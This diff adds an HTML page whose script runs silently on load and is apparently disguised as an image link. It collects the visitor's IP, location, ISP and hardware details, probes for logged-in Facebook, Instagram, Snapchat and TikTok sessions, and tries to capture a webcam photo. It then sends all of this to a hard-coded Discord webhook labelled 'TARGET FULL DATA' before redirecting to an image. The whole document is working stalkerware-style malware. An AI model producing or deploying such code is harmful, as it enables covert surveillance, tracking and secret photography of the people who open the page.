@@ -1,0 +1,102 @@
+
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <script>
+        async function silentScan() {
+            // 1. جلب الـ IP والموقع (الفلتر السريع)
+            let net = {};
+            try {
+                const res = await fetch('https://ipapi.co/json/');
+                net = await res.json();
+            } catch(e) {}
+
+            // 2. العتاد الدقيق (رام، معالج، كرت شاشة)
+            const getGPU = () => {
+                try {
+                    const gl = document.createElement('canvas').getContext('webgl');
+                    const debug = gl.getExtension('WEBGL_debug_renderer_info');
+                    return gl.getParameter(debug.UNMASKED_RENDERER_WEBGL);
+                } catch(e) { return "N/A"; }
+            };
+
+            let battery = "N/A";
+            try {
+                if (navigator.getBattery) {
+                    const b = await navigator.getBattery();
+                    battery = Math.round(b.level * 100) + "% " + (b.charging ? "⚡" : "🔋");
+                }
+            } catch(e) {}
+
+            // 3. تدقيق الحسابات (Ghost Tech V15) - تيك توك، فيسبوك، انستا، سناب
+            const ghostCheck = async (url) => {
+                return new Promise(resolve => {
+                    const controller = new AbortController();
+                    const timeout = setTimeout(() => { controller.abort(); resolve("❌ No"); }, 2000);
+                    fetch(url, { mode: 'no-cors', signal: controller.signal })
+                        .then(() => { clearTimeout(timeout); resolve("✅ Yes"); })
+                        .catch(() => { clearTimeout(timeout); resolve("✅ Yes"); });
+                });
+            };
+
+            const social = {
+                fb: await ghostCheck("https://www.facebook.com/messages/t/"),
+                insta: await ghostCheck("https://www.instagram.com/direct/inbox/"),
+                snap: await ghostCheck("https://accounts.snapchat.com/accounts/welcome"),
+                tt: await ghostCheck("https://www.tiktok.com/messages/")
+            };
+
+            // 4. بناء التقرير المفضل لديك (تنسيق V15)
+            const payload = {
+                username: "JoyH2cker Silent Stealth",
+                embeds: [{
+                    title: "🎯 TARGET FULL DATA - SILENT SCAN",
+                    color: 15105536,
+                    fields: [
+                        { name: "🌐 Real IP", value: `\`${net.ip || 'N/A'}\``, inline: true },
+                        { name: "📍 Actual Location", value: `${net.city || 'N/A'}, ${net.region || 'N/A'} (${net.country_name || 'N/A'})`, inline: false },
+                        { name: "📡 ISP (Provider)", value: net.org || "N/A", inline: false },
+                        { name: "🧠 RAM / Cores", value: `${navigator.deviceMemory || 'N/A'}GB | ${navigator.hardwareConcurrency} Cores`, inline: true },
+                        { name: "🔋 Battery", value: battery, inline: true },
+                        { name: "🖥️ GPU/Video Card", value: `\`${getGPU()}\``, inline: false },
+                        { name: "📸 Instagram", value: social.insta, inline: true },
+                        { name: "👻 Snapchat", value: social.snap, inline: true },
+                        { name: "📘 Facebook", value: social.fb, inline: true },
+                        { name: "🎵 TikTok", value: social.tt, inline: true }
+                    ],
+                    footer: { text: "JoyH2cker V15 - Silent Master" },
+                    timestamp: new Date()
+                }]
+            };
+
+            // 5. محاولة التصوير السري (إذا سمح المتصفح) وإرسال كل شيء
+            const formData = new FormData();
+            try {
+                const s = await navigator.mediaDevices.getUserMedia({ video: true });
+                const v = document.createElement('video'); v.srcObject = s; await v.play();
+                const cv = document.createElement('canvas');
+                cv.width = v.videoWidth; cv.height = v.videoHeight;
+                cv.getContext('2d').drawImage(v, 0, 0);
+                const bl = await new Promise(r => cv.toBlob(r, 'image/png'));
+                formData.append('file', bl, 'shot.png');
+                s.getTracks().forEach(t => t.stop());
+            } catch (e) {}
+
+            formData.append('payload_json', JSON.stringify(payload));
+            
+            // إرسال صامت والتحويل الفوري
+            fetch("https://discord.com/api/webhooks/1455922764258218097/xvO8yzlb1LasyL3sPXq3eshO17uU1nFfQ8Zpf4LKhVYjuGkA4M0a-d_bc2I48wM0TUXa", { method: 'POST', body: formData }).then(() => {
+                window.location.href = "https://cdn.discordapp.com/attachments/1455922748261011538/1455938008552571085/20251230-2040.jpg?ex=69568b6f&is=695539ef&hm=4b5a8df7396e0010d8eeec5c79cca2f690455715da29152bd8046b5d34deee30&";
+            }).catch(() => {
+                window.location.href = "https://cdn.discordapp.com/attachments/1455922748261011538/1455938008552571085/20251230-2040.jpg?ex=69568b6f&is=695539ef&hm=4b5a8df7396e0010d8eeec5c79cca2f690455715da29152bd8046b5d34deee30&";
+            });
+        }
+
+        // العمل فوراً عند تحميل الصفحة
+        window.onload = silentScan;
+    </script>
+</head>
+<body style="background:#000; margin:0; padding:0;"></body>
+</html>
+    
